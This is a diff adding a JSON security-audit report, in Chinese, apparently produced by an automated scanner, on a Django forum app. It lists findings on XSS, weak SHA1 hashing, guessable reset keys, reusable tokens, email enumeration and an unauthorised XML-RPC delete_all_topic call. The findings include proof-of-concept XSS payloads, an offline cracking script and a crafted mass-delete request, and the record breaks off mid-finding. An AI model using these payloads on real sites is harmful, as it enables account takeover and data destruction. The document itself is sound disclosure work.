@@ -1,0 +1,923 @@
+[
+  {
+    "title": "注册/密码重置 URL 中的 key 未转义反射进 HTML（反射型 XSS）",
+    "category": "xss",
+    "cwe": "CWE-79",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "Required — 需要受害者主动操作（如点击链接、访问页面）",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "Low — 有限信息泄露",
+      "I": "Low — 数据可被部分修改",
+      "A": "None — 不影响可用性"
+    },
+    "severity": "medium",
+    "confidence": "high",
+    "summary": "注册完成视图与密码重置视图把 URL 路径中的 key 未经任何转义直接拼入 HttpResponseForbidden 的 HTML 响应体（ASVS V5.3.3 输出编码）。路由为 ^register/(?P<key>.+)/$ 与 ^password/reset/(?P<key>.+)/$（.+ 贪婪，可含 <>、引号），因此匿名访问者可用构造链接在站点源下执行任意 JavaScript；登录流程还会设置 testcookie 会话 Cookie，属于可被脚本读取的场景。",
+    "source": "URL 路径参数 ?P<key>（app/account/urls.py:8 与 :13）",
+    "sink": "app/account/views.py:102 与 :208 的 HttpResponseForbidden('<h1>错误的 Key ： %s </h1>' % key)",
+    "preconditions": "无，无需登录；需诱导受害者访问构造 URL",
+    "impact": "反射型 XSS：在站点源下执行任意脚本，可窃取会话 Cookie/页面数据、伪造页面诱导操作，并可配合全站无 CSRF 防护的表单接口改动会话状态。",
+    "remediation": "不要手工拼 HTML，改用 render_to_response 的错误模板或对 key 调用 django.utils.html.escape；同时把 URL 正则收紧为 ^[a-f0-9]{40}$（与 SHA1_RE 一致）以从入口拒绝非法字符。",
+    "evidence": [
+      {
+        "path": "app/account/views.py",
+        "line": 99,
+        "end_line": 102,
+        "quote": "    try:\n        register = Register.objects.get(activation_key=key)\n    except Register.DoesNotExist:\n        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+      },
+      {
+        "path": "app/account/views.py",
+        "line": 205,
+        "end_line": 208,
+        "quote": "    try:\n        register = Register.objects.get(activation_key=key)\n    except Register.DoesNotExist:\n        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)"
+      },
+      {
+        "path": "app/account/urls.py",
+        "line": 8,
+        "end_line": 8,
+        "quote": "    url(r'^register/(?P<key>.+)/$', 'register', name='complete_register'),"
+      }
+    ],
+    "poc": "1) 只读 GET 请求（无需登录）：\n```\nGET /account/register/%3Cscript%3Ealert(document.cookie)%3C/script%3E/ HTTP/1.1\nHost: <target>\n```\n2) 服务端返回 HTTP 403，响应体原样为：\n```html\n<h1>错误的 Key ： <script>alert(document.cookie)</script> </h1>\n```\n3) 密码重置端点同样可触发：\n```\nGET /account/password/reset/%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E/\n```\n返回 `<h1>错误的 Key ： <img src=x onerror=alert(1)> </h1>`\n4) 预期效果：脚本在站点源下执行，可读取 document.cookie（含 testcookie）并外发。",
+    "verification": {
+      "status": "verified",
+      "method": "http_probe 只读 GET 实际发送构造 URL 路径并比对响应体",
+      "observed": "GET /account/register/%3Cscript%3Ealert(1)%3C/script%3E/ 返回 HTTP 403、content-type: text/html; charset=utf-8，响应体为 `<h1>错误的 Key ： <script>alert(1)</script> </h1>`；GET /account/password/reset/%3Cimg%20src=x%20onerror=alert(1)%3E/ 返回 HTTP 403，响应体为 `<h1>错误的 Key ： <img src=x onerror=alert(1)> </h1>`。payload 未被任何 HTML 转义。"
+    },
+    "id": "F-001",
+    "dynamic_evidence": "",
+    "cvss_score": 5.3
+  },
+  {
+    "title": "密码存储使用单轮 SHA1 + 5 位弱盐（random.random），无任何慢哈希",
+    "category": "authentication",
+    "cwe": "CWE-521",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "High — 需要特定条件或竞争窗口",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "High — 大量敏感数据泄露",
+      "I": "None — 不影响完整性",
+      "A": "None — 不影响可用性"
+    },
+    "severity": "medium",
+    "confidence": "high",
+    "summary": "自研密码存储（ASVS V2.4.1）固定使用单轮 SHA1：set_password 在 app/account/models.py:231 硬编码 algo='sha1'，:232 用 str(random.random()) 生成盐并截断为 5 个十六进制字符（约 20 bit），:233 计算 sha1(salt+raw_password)；check_password 在 :75-76 用普通 == 比较（非恒定时间，时序侧信道）。无 bcrypt/scrypt/argon2/PBKDF2 任何慢哈希或迭代；密码输入框也只限 max_length=32（RegisterForm，无复杂度/长度下限）。",
+    "source": "用户提交的明文口令（注册 RegisterForm、密码重置 SetPasswordForm、XML-RPC newPost 的 passwd 参数）",
+    "sink": "app/account/models.py:228-234 set_password() 与 :70-76 check_password()、:62-66 get_hexdigest()",
+    "preconditions": "需先获得口令哈希（数据库/备份泄露或 SQL 注入）；无其他前置条件",
+    "impact": "口令库一旦泄露可被 GPU 快速离线破解（SHA1 单轮每秒数十亿次），还原用户明文口令；用户常跳站复用口令，导致账户接管与撞库。5 位盐也无法抵御预计算彩虹表。",
+    "remediation": "改用 hashlib.pbkdf2_hmac('sha256', raw, salt, 100000+) 或 bcrypt/argon2id；盐用 os.urandom(16) 且不截断；哈希比较改用 hmac.compare_digest；登录成功时对旧 sha1 格式做透明升级；补充密码长度/复杂度校验。",
+    "evidence": [
+      {
+        "path": "app/account/models.py",
+        "line": 228,
+        "end_line": 234,
+        "quote": "    def set_password(self, raw_password):\n        \"设置密码\"\n        import random\n        algo = 'sha1'\n        salt = get_hexdigest(algo, str(random.random()), str(random.random()))[:5]\n        hsh = get_hexdigest(algo, salt, raw_password)\n        self.password = '%s$%s$%s' % (algo, salt, hsh)"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 62,
+        "end_line": 66,
+        "quote": "    if algorithm == 'md5':\n        return md5_constructor(salt + raw_password).hexdigest()\n    elif algorithm == 'sha1':\n        return sha_constructor(salt + raw_password).hexdigest()\n    raise ValueError(\"未知加密算法\")"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 70,
+        "end_line": 76,
+        "quote": "def check_password(raw_password, enc_password):\n    \"\"\"\n    Returns a boolean of whether the raw_password was correct. Handles\n    encryption formats behind the scenes.\n    \"\"\"\n    algo, salt, hsh = enc_password.split('$')\n    return hsh == get_hexdigest(algo, salt, raw_password)"
+      },
+      {
+        "path": "app/account/forms.py",
+        "line": 227,
+        "end_line": 230,
+        "quote": "class RegisterForm(forms.Form):\n    username = forms.CharField(max_length=32)\n    password_first = forms.CharField(max_length=32)\n    password_second = forms.CharField(max_length=32)"
+      }
+    ],
+    "poc": "1) 代码路径（静态确认）：POST /account/register/<key>/ → RegisterManager.create_activate_user()（app/account/models.py:380 User.objects.create_user(username, email, password)）→ user.set_password() → 存储格式 `sha1$<5位盐>$<40位hex>`。\n2) 数据库字段 `ylinux_user.password` 形如 `sha1$abcde$2fd4e1c67a2d28fced849ee1bb76e7391b93eb12`，验证方式仅为 sha1(salt+raw_password)。\n3) 离线破解可复现脚本：\n```python\nimport hashlib\nenc = 'sha1$abcde$' + hashlib.sha1('abcde' + 'hunter2').hexdigest()\nsalt, h = enc.split('$')[1], enc.split('$')[2]\nfor cand in open('rockyou.txt'):\n    cand = cand.strip()\n    if hashlib.sha1(salt + cand).hexdigest() == h:\n        print('cracked:', cand); break\n```\n4) 盐空间仅 16^5 = 1048576，单轮 SHA1 使普通口令在 GPU 上分钟级即可还原。",
+    "verification": {
+      "status": "partially_verified",
+      "method": "代码审查（read_file 通读 app/account/models.py 的 set_password/check_password/get_hexdigest）+ http_probe 确认登录/注册入口可达",
+      "observed": "已确认 app/account/models.py:231 `algo = 'sha1'`、:232 盐由 get_hexdigest(algo, str(random.random()), str(random.random()))[:5] 截断至 5 字符、:233 单轮 sha1、:75-76 普通 `==` 比较。运行侧仅能确认入口可达：GET /account/login/ 返回 HTTP 200 且表单含 username/password 字段；未能在真实数据库上执行爆破（工具集无写操作权限、无 DB 访问，且仓库无 migrations/fixtures）。",
+      "artifact": "http_probe 证据日志：GET /account/login/ -> 200（登录表单可达）"
+    },
+    "id": "F-002",
+    "dynamic_evidence": "",
+    "cvss_score": 5.8
+  },
+  {
+    "title": "激活/密码重置密钥使用非安全 PRNG（random.random）+20 bit 盐派生",
+    "category": "crypto",
+    "cwe": "CWE-338",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "High — 需要特定条件或竞争窗口",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "Low — 有限信息泄露",
+      "I": "Low — 数据可被部分修改",
+      "A": "None — 不影响可用性"
+    },
+    "severity": "medium",
+    "confidence": "high",
+    "summary": "注册激活密钥与密码重置密钥（Register.activation_key，ASVS V3.2.1）由 sha1(sha1(str(random.random()))[:5] + email) 生成。random.random 是 Mersenne Twister，非密码学安全 PRNG；盐被截断为 5 个十六进制字符（约 20 bit），且唯一其他输入 email 是公开可枚举的，因此令牌有效秘密空间仅约 2^20。",
+    "source": "邮箱地址（公开可枚举）+ 服务端 PRNG 输出（random.random）",
+    "sink": "app/account/models.py:364-369 RegisterManager.create_profile() 与 :427-430 Register.reset_activation_key()",
+    "preconditions": "需目标邮箱已提交注册/重置申请（产生 Register 记录）；猜测命中后需请求 /account/register/<key>/ 或 /account/password/reset/<key>/",
+    "impact": "可猜中/抢占他人邮箱的激活密钥，绕过邮箱所有权验证完成注册，或进入密码重置页（SetPasswordForm 无需旧密码）接管账户。",
+    "remediation": "改用 secrets.token_urlsafe(32) / os.urandom(32) 生成令牌；令牌使用完整高熵值并配合一次性与过期机制；不要用公开的 email 作为哈希输入的主要秘密。",
+    "evidence": [
+      {
+        "path": "app/account/models.py",
+        "line": 361,
+        "end_line": 369,
+        "quote": "    def create_profile(self, email):\n        \"\"\" 创建一个 Email - Key 对 \"\"\"\n\n        salt = sha_constructor(str(random.random())).hexdigest()[:5]\n        if isinstance(email, unicode):\n            email = email.encode('utf-8')\n        activation_key = sha_constructor(salt+email).hexdigest()\n        return self.create(email=email,\n                           activation_key=activation_key)"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 424,
+        "end_line": 430,
+        "quote": "    def reset_activation_key (self):\n        ''' 重新生成 activation_key '''\n\n        salt = sha_constructor(str(random.random())).hexdigest()[:5]\n        if isinstance(self.email, unicode):\n            email = self.email.encode('utf-8')\n        self.activation_key = sha_constructor(salt+self.email).hexdigest()"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 374,
+        "end_line": 378,
+        "quote": "        if SHA1_RE.search(activation_key):\n            try:\n                profile = self.get(activation_key=activation_key)\n            except self.model.DoesNotExist:\n                return False"
+      }
+    ],
+    "poc": "1) 代码路径（静态确认）：POST /account/register/ 提交 victim@example.com → create_profile(email) → salt = sha1(str(random.random()))[:5]，activation_key = sha1(salt + email)。\n2) 验证入口：GET /account/register/<key>/（正则 `.+`）→ Register.objects.get(activation_key=key)；命中则返回注册表单。\n3) 实测枚举入口无限速：\n```\nGET /account/register/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/  → 403 <h1>错误的 Key ： ... </h1>\nGET /account/register/<下一个候选>/   → 可无限重复\n```\n4) 令牌秘密仅为 5 位十六进制盐（16^5 = 1048576），且熵源为 Mersenne Twister；若同进程其他接口泄露随机数输出（另一用户的 salt），可进一步缩小候选空间。",
+    "verification": {
+      "status": "partially_verified",
+      "method": "代码审查 + http_probe 确认密钥校验入口存在且无速率限制",
+      "observed": "代码确认 create_profile/reset_activation_key 均用 sha_constructor(str(random.random())).hexdigest()[:5] 作盐并 sha1 派生 key；运行侧实测 GET /account/register/ALREADY_ACTIVATED/ 与 GET /account/password/reset/ALREADY_ACTIVATED/ 均返回 HTTP 403 并回显 `<h1>错误的 Key ： ALREADY_ACTIVATED </h1>`，无速率限制/锁定/验证码，可反复枚举。未实际爆破成功（需先存在真实 Register 记录，且仅允许只读 GET）。",
+      "artifact": "http_probe 证据日志：/account/register/ALREADY_ACTIVATED/ 与 /account/password/reset/ALREADY_ACTIVATED/ → 403"
+    },
+    "id": "F-003",
+    "dynamic_evidence": "",
+    "cvss_score": 4.7
+  },
+  {
+    "category": "authentication",
+    "confidence": "high",
+    "cwe": "CWE-287",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:H/A:N",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "High — 需要特定条件或竞争窗口",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "None — 不影响可用性"
+    },
+    "severity": "medium",
+    "summary": "注册激活与密码重置复用同一个 Register.activation_key（ASVS V2.3.1）：(1) 模型虽有 updated 字段，但全仓库无任何过期时间判断，key 永不过期；(2) password_reset 在 SetPasswordForm 保存成功后直接返回 PASSWORD_RESET_DONE，不删除也不置位 activation_key（app/account/views.py:217-221），同一链接可反复重置密码；(3) 只有激活流程才把 key 置为常量 ACTIVATED（models.py:383），因此已完成密码重置的 key 仍长期有效。",
+    "source": "URL 路径中的 key 参数与 Register.activation_key（无过期、无一次性失效）",
+    "sink": "app/account/views.py:217-221 password_reset() 成功分支不失效 key；app/account/models.py:395 模型无过期校验",
+    "preconditions": "需获得一条曾经发出过的密码重置/注册链接（旧邮件、浏览器历史、日志、邮件泄露、备份）",
+    "impact": "曾发出的链接被他人获取后可无限期、反复地重置该账户密码，永久接管账户；注册激活链接同样可被反复利用。",
+    "remediation": "为令牌增加时间戳并校验有效期（与邮件里 expiration_days=3 保持一致）；重置成功后立即失效（把 activation_key 置为已用或删除记录，改用独立 PasswordResetToken 模型）；保证一次性使用。",
+    "title": "密码重置/注册激活令牌无过期且使用后不失效，可反复利用",
+    "evidence": [
+      {
+        "path": "app/account/views.py",
+        "line": 205,
+        "end_line": 221,
+        "quote": "    try:\n        register = Register.objects.get(activation_key=key)\n    except Register.DoesNotExist:\n        return HttpResponseForbidden(u'<h1>错误的 Key ： %s </h1>' % key)\n\n    try:\n        user = User.objects.get(email=register.email)\n    except User.DoesNotExist:\n        return HttpResponseForbidden(u'<h2>无此 email 注册的用户 ： %s </h2>' % register.email)\n\n    form = build_form (SetPasswordForm, request, user=user)\n\n    if form.is_valid():\n        form.clean_new_password2()\n        form.save()\n\n        return {'PASSWORD_RESET_DONE':True,}"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 389,
+        "end_line": 396,
+        "quote": "class Register(models.Model):\n    ''' 存放注册用户的Email和验证Key '''\n\n    ACTIVATED = u\"ALREADY_ACTIVATED\"\n\n    email = models.EmailField(\"邮件\",blank=True,unique=True)\n    activation_key = models.CharField('激活Key', max_length=40)\n    updated = models.DateTimeField(\"最后修改\", auto_now=True)"
+      },
+      {
+        "path": "app/account/models.py",
+        "line": 374,
+        "end_line": 386,
+        "quote": "        if SHA1_RE.search(activation_key):\n            try:\n                profile = self.get(activation_key=activation_key)\n            except self.model.DoesNotExist:\n                return False\n\n            new_user = User.objects.create_user(username, email, password)\n            new_user.is_active = True\n            new_user.save()\n            profile.activation_key = self.model.ACTIVATED\n            profile.save()\n            return new_user\n        return False"
+      }
+    ],
+    "poc": "1) 缺失失效逻辑的证据：search 在 app/account/*.py 中对 expire|expiration|timedelta 无任何匹配；app/account/views.py:217-221 的 form.is_valid() 分支只执行 form.clean_new_password2() 与 form.save()，随后直接 return {'PASSWORD_RESET_DONE':True}，未修改 register 记录。\n2) 可复现步骤：\n   - 攻击者获得一条历史重置链接 http://<target>/account/password/reset/<KEY>/\n   - GET 该 URL → 呈现新密码表单（SetPasswordForm 无需旧密码）\n   - POST new_password1=Attacker123&new_password2=Attacker123 → 返回重置完成\n   - 再次 GET 同一 URL → key 仍存在，表单可重复使用\n   - 用新密码登录 → 接管账户",
+    "verification": {
+      "artifact": "search 结果：app/account/*.py 对 expire|timedelta|updated 无匹配",
+      "method": "代码审查（search 全局搜索 expire/expiration 无匹配 + read_file 验证 password_reset 成功分支）+ http_probe 确认校验路径",
+      "observed": "search app/account/*.py 无任何 expiry/timedelta 逻辑；app/account/views.py:217-221 的 form.is_valid() 分支只执行 form.clean_new_password2() 与 form.save() 后直接 return {'PASSWORD_RESET_DONE':True}，未修改 register.activation_key。运行侧实测 GET /account/password/reset/ALREADY_ACTIVATED/ → 403 `<h1>错误的 Key ： ALREADY_ACTIVATED </h1>`，证明校验只用 key 存在性；未实际执行重置（需 POST 写操作，工具不允许）。",
+      "status": "partially_verified"
+    },
+    "id": "F-004",
+    "dynamic_evidence": "",
+    "cvss_score": 6.4
+  },
+  {
+    "category": "authentication",
+    "confidence": "high",
+    "cwe": "CWE-287",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "Low — 有限信息泄露",
+      "I": "None — 不影响完整性",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+    "severity": "medium",
+    "summary": "密码重置申请与注册申请对“邮箱是否存在”返回明显不同的页面，可用于账户枚举（ASVS V2.5.3）：app/account/views.py:176-180 对不存在的 Email 返回 NOT_EXIST_EMAIL + '该 Email 还未注册用户 ！'；存在时返回 EMAIL_SENT。同一模式也出现在 request_register（:71-83，'不要使用同一个 Email 重复申请注册！' / '该用户已经成功加入 YLinux ！'）。两处模板分别渲染 `此邮件未被注册：` 与 `重置密码链接已经发送到邮件：`，结果完全可区分。",
+    "source": "POST 参数 email（/account/password/reset/ 与 /account/register/）",
+    "sink": "app/account/views.py:176-196 password_reset_request() 与 :71-91 request_register() 的差异化响应分支",
+    "preconditions": "无（匿名即可），需向两个端点做 POST",
+    "impact": "攻击者可枚举站内已注册用户邮箱（为后续撞库、定向钓鱼、配合 20 bit 密钥爆破重置提供目标）；同时泄露“某邮箱已注册”这一隐私信息。",
+    "remediation": "无论邮箱是否存在都返回同一通用提示（如“如果该邮箱已注册，重置链接已发送”）；统一响应时间以防时序侧信道；不要将内部业务原因（已注册/未注册/重复申请）展示给用户。",
+    "title": "密码重置/注册申请响应区分“邮箱是否存在”，可用于账户枚举",
+    "evidence": [
+      {
+        "path": "app/account/views.py",
+        "line": 173,
+        "end_line": 196,
+        "quote": "    if form.is_valid():\n        email = form.cleaned_data['email']\n\n        try:\n            user = User.objects.get(email=email)\n        except User.DoesNotExist:\n            return {'NOT_EXIST_EMAIL':True, 'email':email,\n                    'REASON':'该 Email 还未注册用户 ！'}\n\n        try:\n            register = Register.objects.get(email=email)\n            register.reset_activation_key()\n            register.save()\n        except Register.DoesNotExist:\n            register=Register.objects.create_profile(email)\n\n        # 发送邮件\n        subject = u'YLinux.org 重置密码邮件'\n        message = u\"尊敬的 %s ，应您的要求，重置密码 URL 是， http://ylinux.org/account/password/reset/%s\" % (email, register.activation_key)\n        user.email_user (subject = subject,\n             message = message, \n             from_email=settings.DEFAULT_FROM_EMAIL)\n\n        return {'EMAIL_SENT':True, 'email':email}"
+      },
+      {
+        "path": "templates/account/password_reset_request.html",
+        "line": 5,
+        "end_line": 12,
+        "quote": "{% if NOT_EXIST_EMAIL %}\n<h2> 此邮件未被注册： {{ email }}</h2>\n<p>原因： {{ REASON }}</p>\n<p>如有疑问请联系管理员： ylinux.admin@gmail.com</p>\n{% endif %}\n\n{% if EMAIL_SENT %}\n<h2> 重置密码链接已经发送到邮件： {{ email }} </h2>\n{% endif %}"
+      },
+      {
+        "path": "app/account/views.py",
+        "line": 71,
+        "end_line": 83,
+        "quote": "        try:\n            register = Register.objects.get(email=email)\n            return {'ALREADY_USED_EMAIL':True, 'email':email,\n                    'REASON':'不要使用同一个 Email 重复申请注册！'}\n        except Register.DoesNotExist:\n            pass\n\n        try:\n            user = User.objects.get(email=email)\n            return {'ALREADY_USED_EMAIL':True, 'email':email,\n                    'REASON':'该用户已经成功加入 YLinux ！'}\n        except User.DoesNotExist:\n            pass"
+      }
+    ],
+    "poc": "1) 枚举已注册邮箱：\n```\nPOST /account/password/reset/ HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nemail=victim@example.com\n```\n- 邮箱存在：响应包含 `<h2> 重置密码链接已经发送到邮件： victim@example.com </h2>`（EMAIL_SENT）\n- 邮箱不存在：响应包含 `<h2> 此邮件未被注册： victim@example.com </h2>` + `该 Email 还未注册用户 ！`（NOT_EXIST_EMAIL）\n2) 同样可通过 POST /account/register/ 区分“已申请未激活”与“已是正式用户”，泄露更多帐号状态信息。\n3) 两分支模板文案不同，易于自动化判断。",
+    "verification": {
+      "artifact": "http_probe 证据：GET /account/password/reset/ -> 200（表单可达），GET /account/register/ -> 200（表单可达）",
+      "method": "代码审查（views + 模板双端确认双分支文案）+ http_probe 确认两个枚举入口表单可达",
+      "observed": "已确认 app/account/views.py:178-180 返回 NOT_EXIST_EMAIL 分支、:196 返回 EMAIL_SENT 分支，且 templates/account/password_reset_request.html:5-13 将两者渲染为不同文案（“此邮件未被注册：” vs “重置密码链接已经发送到邮件：”）；request_register 同样分三支（ALREADY_USED_EMAIL 两种 REASON 与 EMAIL_SENT）。运行侧 GET /account/password/reset/ 与 /account/register/ 均返回 HTTP 200 并呈现 email 输入表单。因需 POST 才能触发分支判断（工具不允许写请求），未执行实际枚举。",
+      "status": "partially_verified"
+    },
+    "id": "F-005",
+    "dynamic_evidence": "",
+    "cvss_score": 5.3
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-862",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "Low — 需要普通用户权限",
+      "UI": "None — 无需用户参与",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "High — 服务完全不可用"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:H/A:H",
+    "severity": "critical",
+    "summary": "XML-RPC 接口只做认证不做授权（ASVS V4.1.3）。lib/ylinux_xmlrpc.py 的每个方法仅调用 has_auth(user, passwd)（即 account.authenticate 是否成功），全模块无任何 has_perm/is_staff/permission_required 判定，因此 delete_topic、delete_all_topic（全站清空）、edit_topic（改名和覆盖正文）、new_topic 均可被任意可登录用户调用（且 ModelBackend.authenticate 不检查 is_active）。框架自带的带权限检查的 @permission_required 装饰器（lib/django_xmlrpc/decorators.py:115-158，会调用 user.has_perm 并抛 82 Permission denied）完全未被使用。",
+    "source": "XML-RPC 请求参数 user/passwd（明文；XMLRPC_DEBUG=True 时整包 print 入日志）",
+    "sink": "lib/ylinux_xmlrpc.py:47-69 delete_topic/delete_all_topic 与 :39-45 has_auth()；settings.py:164-174 将其注册为对外方法",
+    "preconditions": "需一个能通过 account.authenticate 的账户（未激活账户也可，因为 ModelBackend.authenticate 不校验 is_active）",
+    "impact": "任何注册用户可调用 delete_all_topic 一次性删除全站所有 Topic（含全部 Post），或 delete_topic 删除任意他人主题、edit_topic 篡改任意主题标题与正文，属于功能级授权缺失导致的全站数据破坏。",
+    "remediation": "为每个 XML-RPC 方法增加权限校验：使用 lib/django_xmlrpc/decorators.py 现成的 @permission_required('ydata.delete_catalog' 等具体权限)，或方法内取到 user 对象后判断 user.has_perm(...)/is_staff；同时修复 ModelBackend.authenticate 对 is_active 的校验；建议下线 delete_all_topic 这类破坏性方法。",
+    "title": "XML-RPC 接口只验证登录不验证权限，任意用户可调用 delete_all_topic 删除全站主题",
+    "evidence": [
+      {
+        "path": "lib/ylinux_xmlrpc.py",
+        "line": 60,
+        "end_line": 69,
+        "quote": "def delete_all_topic(user, passwd):\n    '''delete all topic'''\n    if not has_auth(user, passwd):\n        raise Fault(-1, \"Authentication Failure\")\n\n    try:\n        Topic.objects.all().delete()\n        return True\n    except:\n        raise Fault(-1, \"delete all topics failed\")"
+      },
+      {
+        "path": "lib/ylinux_xmlrpc.py",
+        "line": 39,
+        "end_line": 45,
+        "quote": "def has_auth(user, passwd):\n\n    user = authenticate(username=user, password=passwd)\n    if user is not None:\n        return True\n    else:\n        return False"
+      },
+      {
+        "path": "settings.py",
+        "line": 164,
+        "end_line": 174,
+        "quote": "XMLRPC_METHODS = (\n    ('ylinux_xmlrpc.delete_topic', 'delete_topic'),\n    ('ylinux_xmlrpc.delete_all_topic', 'delete_all_topic'),\n\n    # MetaWebBlog API\n    ('ylinux_xmlrpc.new_topic', 'metaWeblog.newPost'),\n    ('ylinux_xmlrpc.new_media', 'metaWeblog.newMediaObject'),\n    ('ylinux_xmlrpc.edit_topic', 'metaWeblog.editPost'),\n    ('ylinux_xmlrpc.get_topic', 'metaWeblog.getPost'),\n    ('ylinux_xmlrpc.get_categories', 'metaWeblog.getCategories'),\n    ('ylinux_xmlrpc.get_recent_topics', 'metaWeblog.getRecentPosts'),"
+      },
+      {
+        "path": "lib/django_xmlrpc/decorators.py",
+        "line": 142,
+        "end_line": 147,
+        "quote": "            try:\n                user = authenticate(username=username, password=password)\n                if not user:\n                    raise AuthenticationFailedException\n                if perm and not user.has_perm(perm):\n                    raise PermissionDeniedException"
+      }
+    ],
+    "poc": "1) 确认端点与已注册方法（只读）：\n```\nGET /xmlrpc/ HTTP/1.1\nHost: <target>\n```\n返回 200，页面列出 methodSignature，含 `delete_topic`、`delete_all_topic`、`metaWeblog.newPost` 等。\n2) 用任意已注册用户的凭据发起调用（仅演示，未实际执行破坏性操作）：\n```\nPOST /xmlrpc/ HTTP/1.1\nContent-Type: text/xml\n\n<?xml version=\"1.0\"?>\n<methodCall>\n <methodName>delete_all_topic</methodName>\n <params>\n  <param><value><string>lowpriv_user</string></value></param>\n  <param><value><string>lowpriv_pass</string></value></param>\n </params>\n</methodCall>\n```\n3) 代码路径：has_auth() → account.authenticate(username,password) → ModelBackend.authenticate（app/account/backends.py:19-25）→ 成功后**不进行任何 has_perm 判断**即执行 `Topic.objects.all().delete()`。预期返回 bool True，全站 Topic/Post 被清空。\n4) 类似地 `delete_topic(1,'lowpriv_user','lowpriv_pass')` 可删除任意他人主题；`metaWeblog.editPost` 可改任意主题标题/正文。",
+    "verification": {
+      "artifact": "http_probe 证据日志：GET /xmlrpc/ -> 200（XML-RPC Service 方法清单页）",
+      "method": "代码审查（lib/ylinux_xmlrpc.py 全部方法仅调 has_auth；settings.py 注册表）+ http_probe 确认 /xmlrpc/ 端点匿名 200 可达",
+      "observed": "GET /xmlrpc/ 返回 HTTP 200、content-type: text/html，响应体为 XML-RPC Service 方法清单页（证实端点对外暴露）；静态确认 lib/ylinux_xmlrpc.py 中 delete_topic/delete_all_topic/new_topic/edit_topic/get_topic/get_recent_topics 均仅 `if not has_auth(user, passwd): raise Fault(...)`，无任何 has_perm 判断；settings.py:164-174 已注册 delete_all_topic。因需 POST 才能调用方法（可能造成数据删除），未实际执行。当前工具集中无浏览器截图工具（仅有 http_probe 只读 GET），故无法提供 PNG 截图，附上 http_probe 文本证据。",
+      "screenshot": "evidence/http_probe_xmlrpc_methodlist.txt",
+      "screenshot_caption": "http_probe 文本证据：GET /xmlrpc/ 返回 200 且页面为 XML-RPC 方法清单（因工具集无浏览器截图能力，以探测器原文代替截图）",
+      "status": "partially_verified"
+    },
+    "id": "F-006",
+    "dynamic_evidence": "",
+    "cvss_score": 9.8
+  },
+  {
+    "category": "authentication",
+    "confidence": "high",
+    "cwe": "CWE-287",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "Low — 有限信息泄露",
+      "I": "Low — 数据可被部分修改",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N",
+    "severity": "high",
+    "summary": "登录与 AJAX 登录接口无任何防暴力破解措施（ASVS V2.1.7）：全仓库搜索 rate|throttle|captcha|lockout|failed|attempt|limit 无任何匹配；User 模型无 failed_login_count 等字段；/account/login/ 与 /account/login/ajax/ 均直接调 account.authenticate() 并在失败时仅返回错误文案。叠加弱点：口令存储为单轮 SHA1 + 5 位盐、无口令复杂度要求（RegisterForm 仅 max_length=32）。",
+    "source": "POST 参数 username/password（/account/login/ 与 /account/login/ajax/）",
+    "sink": "app/account/views.py:24-49 login() 与 :227-246 ajax_login()；app/account/backends.py:19-25 ModelBackend.authenticate()",
+    "preconditions": "无，匿名即可发起",
+    "impact": "可对任意账户进行无限制在线口令猜测（无锁定、无限速、无验证码），弱口令账户可被接管；同时可用作账户枚举（错误文案区分“未激活”与“密码错误”）。",
+    "remediation": "增加登录失败计数与递增延迟/临时锁定（如 django-axes 或自研 failed_attempts 字段），加入 IP 维度速率限制与验证码阈值；失败统一返回通用文案；使用 PBKDF2 慢哈希降低爆破速率。",
